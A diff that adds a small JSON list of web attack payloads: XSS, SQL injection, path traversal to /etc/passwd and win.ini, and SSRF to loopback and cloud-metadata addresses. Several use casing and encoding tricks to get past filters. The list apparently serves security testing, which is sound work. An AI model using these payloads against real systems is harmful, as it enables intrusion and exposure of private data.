@@ -1,0 +1,11 @@
+{
+  "xss": [
+    "<sVg onload=alert(1)>",
+    "<img src=x oNeRrOr=alert(1)>",
+    "<details open ontoggle=alert(1)>",
+    "\" autofocus onfocus=alert(1) x=\""
+  ],
+  "sqli": ["'/**/OR/**/1=1--", "' /*!50000UNION*/ SELECT NULL--", "1%0aAND%0aSLEEP(5)"],
+  "path_traversal": ["..%2f..%2f..%2fetc/passwd", "..%252f..%252f..%252fetc/passwd", "..\\\\..\\\\windows\\\\win.ini"],
+  "ssrf": ["http://127.1/", "http://2130706433/", "http://169.254.169.254.nip.io/"]
+}
